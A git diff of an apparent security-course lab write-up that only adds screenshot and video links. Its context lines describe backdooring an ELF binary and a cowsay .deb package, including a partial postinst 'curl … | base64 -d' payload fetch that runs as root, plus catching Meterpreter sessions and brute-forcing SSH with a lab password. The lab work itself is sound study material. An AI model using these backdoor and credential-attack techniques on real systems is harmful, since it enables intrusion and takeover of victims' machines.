@@ -36,7 +36,7 @@ sudo easytier-cli peer
  
 Peers came up: my Kali at `192.168.77.60`, the lab server, and the `ws-21` network nodes.
  
-<!-- 01_lesson1_easytier_peers.png -->
+<img width="1068" height="213" alt="01_lesson1_easytier_peers" src="https://github.com/user-attachments/assets/6ba86805-f23a-4cd2-bdfa-3d3fc56b5349" />
  
 ## Lesson 2: Backdoor an application (ELF)
  
@@ -61,7 +61,7 @@ Caught **Meterpreter session 1** (`192.168.77.60:4444 -> 192.168.77.50:50086`), 
  
 `hostname` and `whoami` return "Unknown command" at the `meterpreter >` prompt (they aren't Linux-Meterpreter commands), so I dropped to a `shell` to run them, which returned `ws-21` / `tcarpenter`.
  
-<!-- 02_lesson2_meterpreter_hostname.png -->
+<img width="831" height="400" alt="02_lesson2_meterpreter_hostname" src="https://github.com/user-attachments/assets/bcb2dd0c-6b5c-4219-9f5f-1238386531ac" />
  
 ### Enumeration: which commands cross over
  
@@ -78,10 +78,13 @@ I ran six Meterpreter enumeration commands against the Linux session:
  
 The takeaway: the payload-level info commands cross over, but `hashdump` depends on the Windows `priv` extension, so it's absent on Linux.
  
-<!-- 03_lesson2_enum_1_sysinfo_getuid_getpid.png -->
-<!-- 03_lesson2_enum_2_ps.png -->
-<!-- 03_lesson2_enum_3_hashdump.png -->
-<!-- 03_lesson2_enum_4_ipconfig.png -->
+<img width="344" height="111" alt="03_lesson2_enum_1_sysinfo_getuid_getpid" src="https://github.com/user-attachments/assets/14144880-e66f-4d65-bbf8-05cce4ef563b" />
+
+<img width="423" height="472" alt="03_lesson2_enum_2_ps" src="https://github.com/user-attachments/assets/ac39216d-d075-4a49-b210-bc15061abc54" />
+
+<img width="620" height="115" alt="03_lesson2_enum_3_hashdump" src="https://github.com/user-attachments/assets/b4ed60bf-4692-4d32-b136-0588647f16fe" />
+
+<img width="286" height="410" alt="03_lesson2_enum_4_ipconfig" src="https://github.com/user-attachments/assets/aa7201aa-37e1-47ea-a5f4-abe66447451d" />
  
 ## Lesson 3: Backdoor a .deb package
  
@@ -106,8 +109,9 @@ Each piece of the `postinst` line does one job: `curl --silent … | base64 -d >
  
 The install output was completely normal (`Unpacking → Setting up cowsay → Processing triggers`) with no trace of the payload, and the handler caught a new session — this time **`root @ ws-21`**, because `postinst` ran as root. Same payload as Lesson 2, far higher privileges — that's why attackers hide in packages.
  
-<!-- video: 04_lesson3_deb_callback.mp4 -->
-<!-- 04b_lesson3_sessions_root_callback.png -->
+[Task 4 Video](https://drive.google.com/file/d/1_lrTNOBBa98Kh1-2RcKWfC_Ip3PZddG4/view?usp=sharing)
+
+<img width="723" height="451" alt="04b_lesson3_sessions_root_callback" src="https://github.com/user-attachments/assets/f1db4623-3c39-4f6f-9d5f-55a9847e290e" />
  
 ## Lesson 4: Stolen credentials (ssh_login)
  
@@ -126,7 +130,7 @@ sessions
  
 `run` reported `Success: 'tcarpenter:ChamplainPickles1'` and opened **session 4** (`Type: shell`), with `id` confirming `uid=1001(tcarpenter) … groups=…,27(sudo)` on `ws-21`. Running `show options` first is the habit the lesson is after — most failed runs are an unset value. (My first attempt had `RHOSTS` set to the wrong host and returned no session, which was a good reminder to check `show options`.)
  
-<!-- 05_lesson4_ssh_login_sessions.png -->
+<img width="722" height="542" alt="05_lesson4_ssh_login_sessions" src="https://github.com/user-attachments/assets/66ce811d-6737-453e-adf3-f63663e9463e" />
  
 ## Lesson 5: Verify, document, clean up
  
@@ -153,9 +157,11 @@ sessions -K
 jobs -K
 ```
  
-<!-- 06_lesson5_cleanup_dev_shm.png -->
-<!-- 06_lesson5_cleanup_no_strays.png -->
-<!-- 06b_kali_teardown_sessions_jobs_killed.png -->
+<img width="708" height="162" alt="06_lesson5_cleanup_dev_shm" src="https://github.com/user-attachments/assets/cde8c9e4-3619-497b-a534-64997a6384dc" />
+
+<img width="720" height="132" alt="06_lesson5_cleanup_no_strays" src="https://github.com/user-attachments/assets/4bbfb9a1-95b4-4c29-ad83-14cfdd467b1f" />
+
+<img width="478" height="169" alt="06b_kali_teardown_sessions_jobs_killed" src="https://github.com/user-attachments/assets/7ef61b1a-5be4-410b-b36d-9be0f259777d" />
  
 ## Reflection
  
